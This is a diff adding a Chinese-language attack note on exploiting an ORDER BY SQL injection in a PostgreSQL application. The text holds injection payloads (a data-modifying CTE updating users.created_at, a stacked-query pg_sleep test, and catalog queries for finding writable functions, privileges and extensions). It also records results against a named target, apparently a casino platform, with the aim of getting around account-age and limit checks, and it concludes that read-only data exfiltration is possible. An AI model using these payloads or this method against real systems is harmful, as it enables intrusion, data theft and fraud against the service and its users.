@@ -1,0 +1,23 @@
+## 判据（一条 SQL 即可判死）
+
+在 ORDER BY 注入点提交：
+```
+(select cast((WITH u AS (UPDATE public.users SET created_at='2020-01-01 00:00:00+00' WHERE user_id=<id> RETURNING user_id) SELECT count(*) FROM u) as int))
+```
+- 若回 `WITH clause containing a data-modifying statement must be at the top level` ⇒ DML CTE 路线死。
+- 再提交 `1; SELECT pg_sleep(1)`，回 `cannot insert multiple commands into a prepared statement` ⇒ 堆叠路线死。
+- 之后唯一可能：库内已有写函数。用
+  `select coalesce(string_agg(proname,','),'NONE') from pg_proc where pronamespace='<schema>'::regnamespace and prokind='f' and pg_get_functiondef(oid) ~* '(user_limits|update[[:space:]]+(public\.)?users|insert[[:space:]]+into[[:space:]]+(public\.)?users|users[[:space:]]+set|created_at[[:space:]]*=)'`
+  命中 NONE ⇒ 无函数可写目标表。
+
+## 配套核查（同样一次查清）
+- 权限：`select rolsuper, pg_has_role(current_user,'rds_superuser','member') from pg_roles where rolname=current_user`；`has_table_privilege('public.users','UPDATE')` —— 权限有 ≠ 能写，卡点是语句形态。
+- 扩展：`select string_agg(extname||':'||extversion,',') from pg_extension` —— 只有 plpgsql 就说明没有 dblink/postgres_fdw 这类动态 SQL 通道。
+- 触发器/规则：`pg_trigger`(tgisinternal=false) + `pg_rules` —— 均为 NONE 则无借道。
+- 写函数通读：唯一写表函数要 `pg_get_functiondef` 全文，确认它是否碰目标表/有无 EXECUTE 动态 SQL。
+
+## 实测记录（havanafortuna）
+- 角色：postgres，rolsuper=false、rds_superuser 成员，对 users/user_limits/wallets 均有 UPDATE 权限。
+- public 仅 8 个函数：check_and_insert_promo_payout（只 UPDATE wallets(PSC)/INSERT casino_transactions/UPDATE free_spin_bonus）、5 个 refresh_* 聚合刷新、2 个读取聚合数据；无任何函数写 users/user_limits。
+- 扩展仅 plpgsql；无触发器/规则；用户表主键列是 user_id（不是 id）。
+- 结论：该类 ORDER BY SQLi 只能做只读外带（列结构/任意表数据/配置），不能改 created_at、不能改限额、不能绕过账龄闸。
